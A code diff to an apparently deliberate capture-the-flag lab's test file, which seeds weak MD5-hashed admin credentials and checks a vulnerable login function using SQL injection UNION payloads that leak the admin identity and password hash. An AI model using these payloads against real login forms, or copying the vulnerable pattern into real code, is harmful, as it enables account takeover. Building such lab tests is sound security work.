@@ -13,11 +13,11 @@ conn.execute(
 )
 admin_hash = md5_hex("superadministrator")
 conn.execute(
-    "INSERT INTO user VALUES (1, 'admin', 'admin@goodgames.trytopwn.test', ?)",
+    "INSERT INTO user VALUES (1, 'admin', 'admin@goodgames.ttp', ?)",
     (admin_hash,),
 )
 conn.execute(
-    "INSERT INTO user VALUES (2, 'james', 'james@goodgames.trytopwn.test', ?)",
+    "INSERT INTO user VALUES (2, 'james', 'james@goodgames.ttp', ?)",
     (md5_hex("james123"),),
 )
 
@@ -33,19 +33,19 @@ assert vulnerable_login("missing@example.test", "wrong-password") is None
 
 # The player-facing E2E first selects the admin row and discloses its identity.
 identity_payload = (
-    "missing@goodgames.test' UNION SELECT id,username,email,password "
+    "missing@goodgames.ttp' UNION SELECT id,username,email,password "
     "FROM user ORDER BY id LIMIT 1 -- "
 )
 identity = vulnerable_login(identity_payload, "not-the-password")
 assert identity is not None
 assert (identity["username"], identity["email"]) == (
-    "admin", "admin@goodgames.trytopwn.test"
+    "admin", "admin@goodgames.ttp"
 )
 
 # The next UNION places the stored password hash into the username field that
 # the normal account page reflects, matching the real HTTP exploitation path.
 hash_payload = (
-    "missing@goodgames.test' UNION SELECT id,password,email,password "
+    "missing@goodgames.ttp' UNION SELECT id,password,email,password "
     "FROM user WHERE username='admin' -- "
 )
 hash_row = vulnerable_login(hash_payload, "not-the-password")
